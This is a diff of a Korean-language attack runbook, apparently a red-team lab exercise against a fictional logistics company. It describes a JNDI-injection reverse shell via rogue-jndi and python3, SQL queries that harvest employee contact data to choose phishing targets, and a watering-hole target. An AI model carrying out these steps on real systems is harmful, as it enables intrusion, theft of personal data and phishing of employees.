@@ -68,7 +68,12 @@ curl -sk -o /dev/null -w "HTTP %{http_code}  %{time_total}s\n" \
   "https://skylogis.co/api/shipments?trackingNo=SL-202612-000001"
 ```
 
-**확인:** `tmux:listener` 창에서 셸 연결 확인. `skylogis` 사용자 셸이 뜨면 성공.
+**확인:**
+1. `tmux:jndi` — `Sending LDAP reference` + `Sending class` 로그 확인
+2. `tmux:listener` — `skylogis` 사용자 셸 연결 확인
+
+> **참고:** 페이로드는 rogue-jndi + python3 base64 리버스셸이다.
+> bash `Runtime.exec()`는 리다이렉션(`>&`, `/dev/tcp`) 처리 문제로 실패한다 (2026-12-08 실측).
 
 ---
 
@@ -104,11 +109,12 @@ mysql -h 10.20.30.20 -u webapp_user -p skylogis_db
 비밀번호 입력 후 SQL 프롬프트에서:
 
 ```sql
--- A1-06: 테이블 목록
+-- A1-06: 테이블 목록·권한 확인
 SHOW TABLES;
+SHOW GRANTS FOR CURRENT_USER();
 
 -- A1-07: 직원 정보 수집 (피싱 대상 선정 근거)
-SELECT employee_no, employee_name, department, work_email
+SELECT employee_no, employee_name, department, work_email, extension_no
   FROM employees
  ORDER BY department, employee_no;
 
@@ -116,15 +122,18 @@ SELECT employee_no, employee_name, department, work_email
 SELECT * FROM shipment_recipients LIMIT 1;
 SELECT * FROM partner_accounts LIMIT 1;
 
--- A1-09: 추가 정보
-SELECT partner_id, company_name, business_no FROM partners LIMIT 10;
-SELECT shipment_id, tracking_no, status FROM shipments LIMIT 10;
+-- A1-09: 배송·거래처·센터·다운로드 정보
+SELECT shipment_id, tracking_no, partner_id, service_type, current_status FROM shipments LIMIT 10;
+SELECT partner_id, partner_code, partner_name, partner_type, status FROM partners LIMIT 10;
+SELECT * FROM logistics_centers;
+SELECT * FROM portal_downloads;
 ```
 
 **확인할 것:**
 - `employees` 20명 조회 성공 → 2단계 피싱 대상 선정
 - `shipment_recipients`, `partner_accounts` → `ERROR 1142` → 추가 침투 동기
-- `application.properties`에서 API 서버(`10.20.30.30:5000`) 주소 노출 확인
+- `portal_downloads` → `skylogis_waybill_form.zip` 경로 확인 → 4단계 워터링홀 대상
+- `application.properties`에서 API 서버(`10.20.30.30:5000`) 주소 노출 → 인증 없이 고객 PII 조회 가능
 
 ---
 
